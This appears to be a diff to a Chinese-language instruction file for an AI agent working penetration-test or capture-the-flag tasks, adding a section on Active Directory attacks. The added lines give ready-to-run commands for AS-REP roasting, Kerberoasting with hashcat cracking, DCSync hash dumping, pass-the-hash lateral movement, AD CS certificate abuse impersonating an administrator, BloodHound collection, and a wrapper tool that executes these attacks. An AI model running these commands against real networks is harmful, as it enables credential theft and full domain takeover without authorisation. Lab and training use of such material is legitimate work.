@@ -31,3 +31,14 @@
 
 ## 输出
 按 `ollie:` + `Title:` 票据格式输出，所有参数必须回填题干真实网段与目标值：端口枚举 → 口令喷洒 → 域信息收集 → 横向推进 → 落盘结果日志。
+
+
+## 7. 域渗透扩展（v3.0 新增）
+
+- AS-REP Roasting：`impacket-GetNPUsers DOMAIN/ -usersfile users.txt -format hashcat -outputfile asrep.txt -dc-ip DC`（无需密码，针对 `DONT_REQ_PREAUTH` 用户）。
+- Kerberoasting：`impacket-GetUserSPNs DOMAIN/user:pass -request -outputfile kerb.txt -dc-ip DC`，`hashcat -m 13100 kerb.txt rockyou.txt` / `-m 18200` 为 AS-REP。
+- DCSync：`impacket-secretsdump DOMAIN/user:pass@DC -just-dc-ntlm`（需 Replicating Directory Changes 权限）。
+- SMB/WinRM 横向：`crackmapexec smb 10.0.0.0/24 -u user -H <nthash> -d DOMAIN`；`evil-winrm -i HOST -u user -H <nthash>`。
+- AD CS：`certipy find -u user@DOMAIN -p pass -dc-ip DC -stdout`；ESC1/ESC8 模板配置检查；`certipy req -u user@DOMAIN -p pass -ca CA -template Template -upn admin@DOMAIN`。
+- BloodHound：`bloodhound-python -u user -p pass -d DOMAIN -ns DC -c All` 或 `SharpHound.exe -c All --zipfilename bh.zip`；导入后查 shortest path to Domain Admins。
+- `nv_attack tool=adplus args=["--dc","10.0.0.1","--domain","CORP","--user","u","--password","p","--mode","all","--dry-run","--json"]`：统一生成命令并解析输出（`--dry-run` 只出命令；无 `--dry-run` 执行并解析 hash/账户）。
